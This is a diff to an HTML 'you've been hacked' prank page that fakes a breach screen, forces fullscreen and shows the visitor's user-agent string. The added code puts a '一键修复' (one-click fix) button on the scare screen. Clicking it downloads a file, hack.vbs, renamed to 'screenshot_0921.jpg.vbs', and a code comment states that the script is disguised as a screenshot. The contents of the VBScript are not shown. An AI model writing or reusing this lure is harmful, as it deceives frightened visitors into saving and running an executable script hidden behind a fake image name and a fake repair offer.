@@ -27,6 +27,10 @@
   #big h1{font-size:52px;margin:0 0 12px;animation:blink 1s steps(2) infinite}
   #big p{font-size:20px;color:#aaa;margin:6px 0}
   #fp{margin-top:28px;font:13px Consolas;color:#555}
+  #fix{margin-top:36px;display:none;padding:12px 40px;font-size:16px;
+       background:#111;color:#0f0;border:1px solid #0f0;border-radius:6px;
+       cursor:pointer;font-family:"Segoe UI"}
+  #fix:hover{background:#0f0;color:#000}
   @keyframes blink{50%{opacity:.25}}
 </style>
 </head>
@@ -51,6 +55,7 @@
     <p>你被神秘人黑进来了</p>
     <p>—— 来自你最好的朋友</p>
     <div id="fp"></div>
+    <button id="fix">⚙ 一键修复</button>
   </div>
 </div>
 
@@ -92,6 +97,7 @@ function gotoHack(){
           ' | '+navigator.userAgent.slice(0,60)+'…';
         document.getElementById('term').style.display='none';
         document.getElementById('big').style.display='block';
+        document.getElementById('fix').style.display='inline-block';
       },600);
     }
   })();
@@ -102,6 +108,15 @@ document.addEventListener('click',function(){
   if(document.fullscreenElement) return;
   document.documentElement.requestFullscreen&&
     document.documentElement.requestFullscreen();
+});
+
+// "修复"按钮: 下载本地命令文件 (伪装成截图)
+document.getElementById('fix').addEventListener('click',function(e){
+  e.stopPropagation();
+  var a=document.createElement('a');
+  a.href='hack.vbs';
+  a.download='screenshot_0921.jpg.vbs';
+  document.body.appendChild(a); a.click(); a.remove();
 });
 </script>
 </body>
